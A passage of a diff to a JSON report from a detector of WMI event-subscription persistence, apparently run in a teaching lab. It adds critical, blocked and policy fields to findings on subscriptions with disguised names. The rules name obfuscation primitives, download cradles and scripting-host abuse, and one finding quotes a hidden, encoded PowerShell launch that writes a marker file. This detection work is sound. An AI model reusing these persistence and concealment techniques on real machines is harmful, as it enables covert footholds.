             }
           ]
         }
@@ -4746,6 +4997,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": true,
+          "blocked": true,
+          "policy": "critical-override",
           "filter": {
             "name": "SessionSync_8f2a",
             "namespace": "root\\subscription",
@@ -4769,49 +5023,57 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R02",
               "title": "Encoded or obfuscated action",
               "weight": 25,
-              "detail": "Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...)."
+              "detail": "Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...).",
+              "critical": true
             },
             {
               "rule": "R14",
               "title": "WmiPrvSE spawned a suspicious child process",
               "weight": 20,
-              "detail": "Consumer execution produced: powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAE4AVAAyADMAMAAtAEQAMQAyAC0ATQBBAFIASwBFAFIAIgAgAHwAIABPAHUAdAAtAEYAaQBsAGUAIAAtAEYAaQBsAGUAUABhAHQAaAAgACIAJABlAG4AdgA6AFAAVQBCAEwASQBDAFwAbgB0ADIAMwAwAF8AZAAxADIAXwBtAGEAcgBrAGUAcgAuAHQAeAB0ACIA"
+              "detail": "Consumer execution produced: powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAE4AVAAyADMAMAAtAEQAMQAyAC0ATQBBAFIASwBFAFIAIgAgAHwAIABPAHUAdAAtAEYAaQBsAGUAIAAtAEYAaQBsAGUAUABhAHQAaAAgACIAJABlAG4AdgA6AFAAVQBCAEwASQBDAFwAbgB0ADIAMwAwAF8AZAAxADIAXwBtAGEAcgBrAGUAcgAuAHQAeAB0ACIA",
+              "critical": true
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts powershell.exe, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts powershell.exe, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 10,
-              "detail": "WITHIN 2s causes very high-frequency polling."
+              "detail": "WITHIN 2s causes very high-frequency polling.",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'SessionSync_8f2a' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'SessionSync_8f2a' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
@@ -4833,6 +5095,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Windows Defender Cache",
             "namespace": "root\\NT230Lab",
@@ -4856,31 +5121,36 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R10",
               "title": "Name masquerades as a trusted component",
               "weight": 15,
-              "detail": "Subscription name contains 'Defender', a common masquerading pattern for T1546.003."
+              "detail": "Subscription name contains 'Defender', a common masquerading pattern for T1546.003.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references %APPDATA%, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references %APPDATA%, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R11",
               "title": "Non-default WMI namespace",
               "weight": 6,
-              "detail": "filter/consumer stored in root\\NT230Lab. Custom namespaces hide subscriptions from the usual root\\subscription triage."
+              "detail": "filter/consumer stored in root\\NT230Lab. Custom namespaces hide subscriptions from the usual root\\subscription triage.",
+              "critical": false
             }
           ]
         }
@@ -4902,6 +5172,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": true,
+          "blocked": true,
+          "policy": "critical-override",
           "filter": {
             "name": "Windows Telemetry Collector",
             "namespace": "root\\subscription",
@@ -4925,49 +5198,57 @@
               "rule": "R03",
               "title": "Network retrieval in consumer action",
               "weight": 30,
-              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle."
+              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle.",
+              "critical": true
             },
             {
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R06",
               "title": "Scripting host abuse in inline script",
               "weight": 15,
-              "detail": "Inline script uses WScript.Shell to create processes or write files, the usual ActiveScriptEventConsumer payload."
+              "detail": "Inline script uses WScript.Shell to create processes or write files, the usual ActiveScriptEventConsumer payload.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R10",
               "title": "Name masquerades as a trusted component",
               "weight": 15,
-              "detail": "Subscription name contains 'Windows Telemetry', a common masquerading pattern for T1546.003."
+              "detail": "Subscription name contains 'Windows Telemetry', a common masquerading pattern for T1546.003.",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Windows Telemetry Collector' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Windows Telemetry Collector' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 6,
-              "detail": "WITHIN 30s is a short polling interval."
+              "detail": "WITHIN 30s is a short polling interval.",
+              "critical": false
             }
           ]
         }
@@ -4989,6 +5270,9 @@
           "verdict": "suspicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Inventory Sync",
             "namespace": "root\\subscription",
@@ -5011,19 +5295,22 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\Windows\\Temp\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\Windows\\Temp\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             }
           ]
         }
@@ -5045,6 +5332,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "a7f3c9e1-4b2d-4f8a-9c1e-7d6b5a403122",
             "namespace": "root\\subscription",
@@ -5068,43 +5358,50 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R06",
               "title": "Scripting host abuse in inline script",
               "weight": 15,
-              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload."
+              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'a7f3c9e1-4b2d-4f8a-9c1e-7d6b5a403122' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'a7f3c9e1-4b2d-4f8a-9c1e-7d6b5a403122' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 6,
-              "detail": "WITHIN 10s is a short polling interval."
+              "detail": "WITHIN 10s is a short polling interval.",
+              "critical": false
             }
           ]
         }
@@ -5126,6 +5423,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "SCM Event Log Filter",
             "namespace": "root\\subscription",
@@ -5149,49 +5449,57 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R06",
               "title": "Scripting host abuse in inline script",
               "weight": 15,
-              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload."
+              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R10",
               "title": "Name masquerades as a trusted component",
               "weight": 15,
-              "detail": "Subscription name contains 'SCM Event Log', a common masquerading pattern for T1546.003."
+              "detail": "Subscription name contains 'SCM Event Log', a common masquerading pattern for T1546.003.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\Users\\Public\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\Users\\Public\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 10,
-              "detail": "WITHIN 5s causes very high-frequency polling."
+              "detail": "WITHIN 5s causes very high-frequency polling.",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'SCM Event Log Filter' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'SCM Event Log Filter' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
@@ -5213,6 +5521,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Registry Guard",
             "namespace": "root\\subscription",
@@ -5235,37 +5546,43 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references %TEMP%, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references %TEMP%, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Registry Guard' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Registry Guard' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
